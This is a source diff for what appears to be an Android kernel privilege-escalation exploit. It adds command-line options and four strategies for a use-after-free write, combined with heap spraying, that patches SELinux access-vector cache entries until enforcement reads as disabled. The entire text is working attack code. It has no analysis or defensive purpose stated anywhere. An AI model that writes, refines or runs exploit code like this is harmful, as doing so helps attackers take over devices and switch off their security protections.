@@ -1908,6 +1908,8 @@ int main(int argc, char **argv) {
 
     long spray_n = 4096, spread_ms = 300;
     long patch_delay_ms = 30;
+    long avc_mode = 0;   /* 0=newest, 1=allcand, 2=percan, 3=classic */
+    long attempts = 4;
     int cpu = 0;
     const char *syms = "/data/local/tmp/ko-syms-5.10.246-diting.txt";
 
@@ -1944,6 +1946,15 @@ int main(int argc, char **argv) {
             syms = argv[++i];
         else if (!strcmp(argv[i], "--patch-delay") && i + 1 < argc)
             patch_delay_ms = atol(argv[++i]);
+        else if (!strcmp(argv[i], "--avc-mode") && i + 1 < argc) {
+            char *m = argv[++i];
+            if (!strcmp(m, "newest")) avc_mode = 0;
+            else if (!strcmp(m, "allcand")) avc_mode = 1;
+            else if (!strcmp(m, "percan")) avc_mode = 2;
+            else if (!strcmp(m, "classic")) avc_mode = 3;
+        }
+        else if (!strcmp(argv[i], "--attempts") && i + 1 < argc)
+            attempts = atol(argv[++i]);
         else {
             usage(argv[0]);
             return 2;
@@ -2282,25 +2293,67 @@ int main(int argc, char **argv) {
             printf("[-] avc: no candidate node\n");
             break;
         }
-        /* Pick the newest candidate (last allocated): security:setenforce
-         * is checked after file:write, so the newest avc_node is the one
-         * we need.  Patch only it to avoid touching a file:write node
-         * that may carry extended permissions (xp_node).  Retry up to 4
-         * rounds (fresh B trigger) if the newest is not setenforce. */
+        /* AVC mode dispatch:
+         *   0 = newest (patch newest cand only; attempts rounds)
+         *   1 = allcand (patch all candidates then R)
+         *   2 = percan (per-candidate retry with R)
+         *   3 = classic (single node, upstream style) */
         {
             int rep_n = (int)(rb.ncand > 8 ? 8 : rb.ncand);
-            int ci = rep_n - 1;
 
-            (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);
-            spray_drain();
-            usleep(patch_delay_ms * 1000);
-            if (write(go, "R", 1) != 1)
-                break;
-            if (read_full(st, &enf, sizeof(enf)) != 0)
-                break;
-            printf("[*] avc: newest-cand[%d] enforce=%u\n", ci, enf);
-            if (enf == 0)
-                avc_ok = 1;
+            if (avc_mode == 0) {
+                int ci = rep_n - 1;
+
+                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
+                                       spread_ms);
+                spray_drain();
+                usleep(patch_delay_ms * 1000);
+                if (write(go, "R", 1) == 1 &&
+                    read_full(st, &enf, sizeof(enf)) == 0) {
+                    printf("[*] avc: newest-cand[%d] enforce=%u\n",
+                           ci, enf);
+                    if (enf == 0) avc_ok = 1;
+                }
+            } else if (avc_mode == 1) {
+                for (int ci = 0; ci < rep_n; ci++) {
+                    (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
+                                           spread_ms);
+                    spray_drain();
+                }
+                usleep(patch_delay_ms * 1000);
+                if (write(go, "R", 1) == 1 &&
+                    read_full(st, &enf, sizeof(enf)) == 0) {
+                    printf("[*] avc: allcand(%d) sweep enforce=%u\n",
+                           rep_n, enf);
+                    if (enf == 0) avc_ok = 1;
+                }
+            } else if (avc_mode == 2) {
+                for (int ci = rep_n - 1; ci >= 0 && !avc_ok; ci--) {
+                    for (int t = 0; t < 2 && !avc_ok; t++) {
+                        (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
+                                               spread_ms);
+                        spray_drain();
+                        usleep(patch_delay_ms * 1000);
+                        if (write(go, "R", 1) != 1)
+                            break;
+                        if (read_full(st, &enf, sizeof(enf)) != 0)
+                            break;
+                        printf("[*] avc: percan[%d] try %d enforce=%u\n",
+                               ci, t + 1, enf);
+                        if (enf == 0) avc_ok = 1;
+                    }
+                }
+            } else {
+                (void)direct_uaf_write(rb.cand[0] + 28, spray_n,
+                                       spread_ms);
+                spray_drain();
+                usleep(patch_delay_ms * 1000);
+                if (write(go, "R", 1) == 1 &&
+                    read_full(st, &enf, sizeof(enf)) == 0) {
+                    printf("[*] avc: classic[0] enforce=%u\n", enf);
+                    if (enf == 0) avc_ok = 1;
+                }
+            }
         }
         if (!avc_ok)
             continue;
